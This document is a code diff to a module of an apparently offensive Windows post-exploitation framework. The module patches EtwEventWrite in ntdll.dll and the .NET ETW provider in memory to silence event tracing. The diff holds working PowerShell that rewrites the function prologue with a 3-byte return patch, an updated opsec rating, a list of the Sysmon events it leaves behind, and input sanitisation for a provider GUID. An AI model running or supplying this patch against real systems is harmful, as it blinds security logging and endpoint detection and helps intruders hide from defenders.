@@ -47,12 +47,26 @@ from winxploit.core.module_result import (
     CheckResult,
     ModuleResult,
 )
+from winxploit.utils.locale import sanitize_command_arg
 
 # ---------------------------------------------------------------------------
 # Constants
 # ---------------------------------------------------------------------------
 
 # PowerShell script: Patch EtwEventWrite in ntdll.dll
+#
+# Patch: xor eax, eax; ret  (0x33, 0xC0, 0xC3)
+# This returns STATUS_SUCCESS (0) and properly terminates the function.
+# A single-byte 0xC3 (ret) alone risks stack corruption because the
+# caller expects the callee to handle the standard prologue.  Writing
+# 3 bytes covers the prologue and ensures a clean return with eax=0.
+#
+# LIMITATION: logman.exe stop/delete only stops ETW *trace sessions*;
+# it does NOT disable the ETW *provider* itself.  Provider-level
+# control requires registry modification under:
+#   HKLM\SYSTEM\CurrentControlSet\Control\WMI\Autologger\<LoggerName>
+# The registry-based approach is available via the "disable_provider"
+# technique combined with manual Autologger key manipulation.
 _PATCH_ETWWRITE_PS = textwrap.dedent(r"""
 $Win32 = @"
 using System;
@@ -75,13 +89,16 @@ if ($addr -eq [IntPtr]::Zero) {
     exit
 }
 $oldProtect = 0
-[Win32ETW]::VirtualProtect($addr, [uint32]1, 0x40, [ref]$oldProtect)
-[System.Runtime.InteropServices.Marshal]::WriteByte($addr, 0xC3)
-[Win32ETW]::VirtualProtect($addr, [uint32]1, $oldProtect, [ref]$oldProtect)
+[Win32ETW]::VirtualProtect($addr, [uint32]3, 0x40, [ref]$oldProtect)
+$patch = [Byte[]](0x33, 0xC0, 0xC3)
+[System.Runtime.InteropServices.Marshal]::Copy($patch, 0, $addr, 3)
+[Win32ETW]::VirtualProtect($addr, [uint32]3, $oldProtect, [ref]$oldProtect)
 Write-Output "ETW_PATCH_SUCCESS"
 """).strip()
 
 # PowerShell script: Patch .NET ETW provider
+# Uses the same 3-byte prologue patch (xor eax, eax; ret) as the main
+# EtwEventWrite patch but confirms CLR is loaded first.
 _PATCH_DOTNET_ETW_PS = textwrap.dedent(r"""
 $Win32 = @"
 using System;
@@ -110,9 +127,10 @@ if ($etwAddr -eq [IntPtr]::Zero) {
     exit
 }
 $oldProtect = 0
-[Win32DotNetETW]::VirtualProtect($etwAddr, [uint32]1, 0x40, [ref]$oldProtect)
-[System.Runtime.InteropServices.Marshal]::WriteByte($etwAddr, 0xC3)
-[Win32DotNetETW]::VirtualProtect($etwAddr, [uint32]1, $oldProtect, [ref]$oldProtect)
+[Win32DotNetETW]::VirtualProtect($etwAddr, [uint32]3, 0x40, [ref]$oldProtect)
+$patch = [Byte[]](0x33, 0xC0, 0xC3)
+[System.Runtime.InteropServices.Marshal]::Copy($patch, 0, $etwAddr, 3)
+[Win32DotNetETW]::VirtualProtect($etwAddr, [uint32]3, $oldProtect, [ref]$oldProtect)
 Write-Output "DOTNET_ETW_PATCH_SUCCESS"
 """).strip()
 
@@ -180,11 +198,12 @@ class ETWPatchModule(BaseModule):
                  "Windows Server 2019", "Windows Server 2022"]
     required_privileges: list[str] = []
     required_access = RequiredAccess.LOCAL_SHELL
-    opsec_rating = OpsecRating.MEDIUM
+    opsec_rating = OpsecRating.HIGH
     opsec_artifacts = [
-        "Memory modification in ntdll.dll (detectable by EDR integrity checks)",
-        "PowerShell Add-Type compilation event",
-        "logman.exe process creation (provider disable technique)",
+        "Memory modification in ntdll.dll (detectable by EDR integrity checks / Sysmon EID 7)",
+        "PowerShell Add-Type compilation event (Sysmon EID 1 for csc.exe)",
+        "logman.exe process creation (provider disable technique -- Sysmon EID 1)",
+        "Note: logman only stops trace sessions, not the provider itself",
     ]
     reliability = Reliability.STABLE
     cleanup_supported = True
@@ -494,6 +513,13 @@ class ETWPatchModule(BaseModule):
             resolved = _KNOWN_PROVIDERS[provider_guid.lower()]
             output_lines.append(f"[*] Resolved '{provider_guid}' -> {resolved}")
             provider_guid = resolved
+
+        # Sanitize the GUID to prevent command injection
+        try:
+            sanitize_command_arg(provider_guid)
+        except ValueError as exc:
+            output_lines.append(f"[-] Invalid PROVIDER_GUID: {exc}")
+            return False
 
         return await self._disable_provider_by_guid(
             session, provider_guid, output_lines, artifacts
